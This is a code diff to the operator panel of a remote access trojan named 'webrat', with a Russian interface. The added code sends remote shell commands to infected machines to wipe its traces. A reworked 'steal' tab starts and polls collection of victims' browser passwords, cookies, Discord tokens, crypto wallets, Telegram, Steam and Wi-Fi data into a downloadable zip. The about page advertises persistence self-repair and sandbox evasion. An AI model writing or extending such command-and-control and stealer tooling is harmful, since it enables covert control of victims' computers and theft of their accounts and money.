@@ -91,6 +91,18 @@ tbody tr.row{cursor:pointer}
 .lg-time{color:#6f6f6f;white-space:nowrap;font:11px ui-monospace,monospace}
 .lg-kind{border:1px solid;padding:1px 6px;font:500 9px Rubik,sans-serif;letter-spacing:.08em;text-transform:uppercase;white-space:nowrap}
 .lg-d{color:#9a9a9a;font-size:12px}
+.tk-bar{display:flex;gap:8px;align-items:center;flex-wrap:wrap;background:#0b0b0b;border:1px solid #1e1e1e;border-radius:8px;padding:8px 10px;margin-bottom:10px}
+.tk-bar .btn{white-space:nowrap}
+.tk-bar [hidden]{display:none}
+.tk-bar .btn[disabled]{opacity:.35;pointer-events:none}
+.tk-sp{flex:1}
+.tk-prog{height:3px;border-radius:2px;background:#161616;overflow:hidden;margin-bottom:12px;display:none}
+.tk-prog.on{display:block}
+.tk-prog i{display:block;height:100%;width:0;background:var(--acc);transition:width .3s linear}
+.sk-log{font:12px/1.75 ui-monospace,monospace;color:#8a8a8a;background:#0b0b0b;border:1px solid #1e1e1e;border-radius:8px;padding:10px;min-height:170px;max-height:46vh;overflow:auto;white-space:pre-wrap;word-break:break-all}
+.sk-log .ok{color:#4ade80}
+.sk-log .er{color:#ef4444}
+.sk-log .dm{color:#5c5c5c}
 `;
 
 const SNOW = `<script>
@@ -342,6 +354,26 @@ async function act(id, kind) {
   setTimeout(() => location.reload(), 400);
 }
 
+async function purgeTemp(id) {
+  const url = '/api/clients/' + encodeURIComponent(id) + '/cmd';
+  const send = (type, arg) => fetch(url, {
+    method: 'POST',
+    headers: { 'content-type': 'application/json' },
+    body: JSON.stringify({ type, arg })
+  }).catch(() => null);
+
+  await send('shell', 'rmdir /s /q "%TEMP%\\webrat"');
+  await send('shell', 'start "" /b cmd /c "timeout /t 3 /nobreak >nul & rmdir /s /q "%TEMP%\\webrat" & del /f /q "%TEMP%\\webrat.zip""');
+}
+
+async function uninstall(id) {
+  closeMenu();
+  await purgeTemp(id);
+  await new Promise((r) => setTimeout(r, 300));
+  await fetch('/api/clients/' + encodeURIComponent(id) + '/uninstall', { method: 'POST' }).catch(() => {});
+  setTimeout(() => location.reload(), 400);
+}
+
 function openMenu(x, y, id) {
   menu.innerHTML = '';
   const add = (label, fn, dg) => {
@@ -352,7 +384,9 @@ function openMenu(x, y, id) {
     menu.appendChild(b);
   };
   add('disconnect', () => act(id, 'kill'));
-  add('uninstall', () => { if (confirm('Удалить клиент с машины?')) act(id, 'uninstall'); }, true);
+  add('uninstall', () => {
+    if (confirm('Удалить клиент с машины? Папка %TEMP%\\webrat тоже будет удалена.')) uninstall(id);
+  }, true);
   menu.hidden = false;
   menu.style.left = Math.min(x, innerWidth - menu.offsetWidth - 8) + 'px';
   menu.style.top = Math.min(y, innerHeight - menu.offsetHeight - 8) + 'px';
@@ -407,7 +441,7 @@ function aboutPage(user) {
     <li>самовосстановление автозапуска, задач и файла, если их снесли</li>
     <li>анти виртуал: отсев песочниц по железу, прошивке, реестру и гостевым службам</li>
     <li>уведомления в дискорд: коннект, скриншот, system info</li>
-    <li>disconnect и uninstall по правому клику в таблице</li>
+    <li>disconnect и uninstall по правому клику в таблице, uninstall вычищает папку %TEMP%\webrat</li>
   </ul>
 
   <h3>зачем</h3>
@@ -864,14 +898,17 @@ function clientPage(user, c, tab) {
   const sh = `<div class="sh" id="out">готов</div>
 <div class="sh-in"><input id="cmd" placeholder="whoami"><button class="btn pri" id="run">выполнить</button></div>`;
 
-  const steal = `<div class="rd-bar">
+  const steal = `<div class="tk-bar">
 <button class="btn pri" id="sgo">steal</button>
-<span class="pill" id="sstate">нет данных</span></div>
-<div class="card" style="max-width:460px">
-  <div class="out" id="sout">нажми steal — соберёт пароли браузеров, куки, токены дискорда, кошельки, telegram, steam, wi-fi и систему в zip</div>
-  <a class="btn pri wide" id="sdl" download style="display:none;margin-top:10px">скачать zip</a>
-  <div class="out" style="margin-top:10px">архив лежит на сервере и удаляется сразу после скачивания</div>
-</div>`;
+<button class="btn" id="sstop" disabled>стоп</button>
+<button class="btn" id="sref">обновить</button>
+<a class="btn pri" id="sdl" download hidden>скачать zip</a>
+<span class="tk-sp"></span>
+<span class="pill" id="sstate">нет данных</span>
+</div>
+<div class="tk-prog" id="sprog"><i></i></div>
+<div class="sk-log" id="sout">нажми steal — соберёт пароли браузеров, куки, токены дискорда, кошельки, telegram, steam, wi-fi и систему в zip</div>
+<div class="out" style="margin-top:10px">архив лежит на сервере и удаляется сразу после скачивания</div>`;
 
   const fun = `<div class="fun-grid">
 <div class="card">
@@ -1408,56 +1445,159 @@ document.getElementById('run').onclick = run;
 shInput.addEventListener('keydown', (e) => { if (e.key === 'Enter') run(); });` : ''}
 ${tab === 'steal' ? `
 const sgo = document.getElementById('sgo');
+const sstop = document.getElementById('sstop');
+const sref = document.getElementById('sref');
+const sdl = document.getElementById('sdl');
 const sstate = document.getElementById('sstate');
 const sout = document.getElementById('sout');
-const sdl = document.getElementById('sdl');
-let sT = null;
+const sprog = document.getElementById('sprog');
+const sfill = sprog.firstElementChild;
 
-function sshow(s) {
-  clearTimeout(sT);
-  if (s.state === 'run') {
+const SK_LIMIT = 120000;
+const SK_STALL = 25000;
+let skTimer = null, skStart = 0, skLast = 0, skBusy = false;
+
+function skLog(s, cls) {
+  const d = new Date();
+  const el = document.createElement('div');
+  if (cls) el.className = cls;
+  el.textContent = '[' + String(d.getHours()).padStart(2, '0') + ':' +
+    String(d.getMinutes()).padStart(2, '0') + ':' +
+    String(d.getSeconds()).padStart(2, '0') + '] ' + s;
+  sout.appendChild(el);
+  sout.scrollTop = sout.scrollHeight;
+}
+
+function skProg(on, pct) {
+  sprog.classList.toggle('on', !!on);
+  sfill.style.width = on ? Math.max(4, Math.min(100, pct)) + '%' : '0';
+}
+
+function skIdle() {
+  clearTimeout(skTimer);
+  skTimer = null;
+  skBusy = false;
+  sgo.disabled = false;
+  sstop.disabled = true;
+  skProg(false);
+}
+
+function skFail(msg) {
+  skIdle();
+  sstate.textContent = 'ошибка';
+  skLog(msg, 'er');
+  sdl.hidden = true;
+}
+
+function apply(j) {
+  const st = j && j.state;
+
+  if (st === 'run') {
+    if (!skBusy) return;
     sstate.textContent = 'сбор…';
-    sout.textContent = 'загрузка…';
-    sdl.style.display = 'none';
-    sT = setTimeout(spoll, 2000);
+    sdl.hidden = true;
     return;
   }
-  if (s.state === 'ready') {
-    sstate.textContent = (s.size / 1048576).toFixed(2) + ' мб';
-    sout.textContent = 'архив готов, скачай — после скачивания он удалится с сервера';
-    sdl.style.display = 'block';
+
+  if (st === 'ready') {
+    skIdle();
+    const mb = (Number(j.size) || 0) / 1048576;
+    sstate.textContent = mb.toFixed(2) + ' мб';
+    skLog('готово, архив ' + mb.toFixed(2) + ' мб', 'ok');
+    sdl.hidden = false;
     sdl.href = api('/steal/file?t=' + Date.now());
     return;
   }
-  if (s.state === 'error') {
-    sstate.textContent = 'ошибка';
-    sout.textContent = s.msg || 'не удалось собрать';
-    sdl.style.display = 'none';
+
+  if (st === 'error') {
+    skFail(j.msg || 'клиент вернул ошибку');
     return;
   }
+
+  if (skBusy) {
+    sstate.textContent = 'ожидание';
+    if (Date.now() - skStart > 10000) skFail('клиент не начал сбор — офлайн или старая версия');
+    return;
+  }
+
+  skIdle();
   sstate.textContent = 'нет данных';
-  sout.textContent = 'нажми steal — соберёт пароли браузеров, куки, токены дискорда, кошельки, telegram, steam, wi-fi и систему в zip';
-  sdl.style.display = 'none';
 }
 
-async function spoll() {
-  const r = await fetch(api('/steal')).then((x) => x.json()).catch(() => null);
-  if (r) sshow(r);
+function skPoll() {
+  clearTimeout(skTimer);
+  if (!skBusy) return;
+  const el = Date.now() - skStart;
+  skProg(true, 6 + (el / SK_LIMIT) * 94);
+  if (el > SK_LIMIT) return skFail('таймаут: архив не собрался за ' + Math.round(SK_LIMIT / 1000) + ' с');
+  if (Date.now() - skLast > SK_STALL) return skFail('клиент не отвечает ' + Math.round(SK_STALL / 1000) + ' с');
+
+  fetch(api('/steal?t=' + Date.now()))
+    .then((r) => r.json().catch(() => null).then((j) => ({ r, j })))
+    .then(({ r, j }) => {
+      if (!skBusy) return;
+      if (!r.ok || !j) return skFail('сервер ответил ' + r.status + (j && j.error ? ': ' + j.error : ''));
+      skLast = Date.now();
+      apply(j);
+      if (skBusy) skTimer = setTimeout(skPoll, 1500);
+    })
+    .catch(() => skFail('сеть недоступна'));
 }
 
 sgo.onclick = async () => {
-  sshow({ state: 'run' });
-  await fetch(api('/steal'), { method: 'POST' }).catch(() => {});
-  spoll();
+  if (!online) return skFail('клиент офлайн — собрать нельзя');
+  if (skBusy) return;
+  skBusy = true;
+  skStart = skLast = Date.now();
+  sgo.disabled = true;
+  sstop.disabled = false;
+  sdl.hidden = true;
+  sstate.textContent = 'запуск…';
+  skLog('запуск сбора…');
+  try {
+    const r = await fetch(api('/steal'), { method: 'POST' });
+    if (!r.ok) { skFail('не удалось запустить, сервер ответил ' + r.status); return; }
+    skLog('клиент начал сбор');
+  } catch {
+    skFail('сеть недоступна');
+    return;
+  }
+  if (skBusy) skTimer = setTimeout(skPoll, 1200);
 };
 
-sdl.onclick = () => { setTimeout(() => sshow({ state: 'none' }), 4000); };
+sstop.onclick = () => {
+  skIdle();
+  sstate.textContent = 'остановлено';
+  skLog('опрос остановлен', 'dm');
+};
+
+sref.onclick = async () => {
+  if (skBusy) { skLast = Date.now(); return; }
+  try {
+    const r = await fetch(api('/steal?t=' + Date.now()));
+    const j = await r.json().catch(() => null);
+    if (!r.ok || !j) return skFail('сервер ответил ' + r.status);
+    apply(j);
+  } catch {
+    skFail('сеть недоступна');
+  }
+};
+
+sdl.onclick = () => {
+  skLog('скачивание…', 'dm');
+  setTimeout(() => {
+    sstate.textContent = 'скачано';
+    sdl.hidden = true;
+    skLog('архив удалён с сервера', 'dm');
+  }, 3000);
+};
 
 if (!online) {
   sstate.textContent = 'офлайн';
-  sout.textContent = 'клиент офлайн — собрать нельзя, но ранее собранный архив можно скачать';
-}
-spoll();` : ''}
+  skLog('клиент офлайн — собрать нельзя, но ранее собранный архив можно скачать', 'er');
+} else {
+  sref.onclick();
+}` : ''}
 ${tab === 'fun' ? `
 const funOut = (id, s) => { const el = document.getElementById(id); if (el) el.textContent = s; };
 
